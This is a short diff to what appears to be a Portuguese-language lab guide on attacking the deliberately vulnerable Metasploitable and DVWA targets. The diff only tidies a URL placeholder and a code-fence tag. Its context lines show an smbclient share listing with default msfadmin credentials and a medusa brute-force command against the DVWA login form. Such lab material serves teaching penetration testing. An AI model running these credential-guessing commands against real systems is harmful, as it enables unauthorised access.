@@ -101,9 +101,9 @@ smbclient -L //192.168.56.101 -U msfadmin%msfadmin
 
  o DVWA (Damn Vulnerable Web Application) é uma aplicação PHP/MySQL intencionalmente vulnerável. Pode ser acessado do seguinte método:
 
-http://<IP>/dvwa
+http://IP/dvwa
 
-```
+```bash
 medusa -h 192.168.56.101 -U users.txt -P passwords.txt -M http \
   -m PAGE: '/dvwa/login.php' \
   -m FORM: 'username=^USER^&password=^PASS^&Login=Login' \
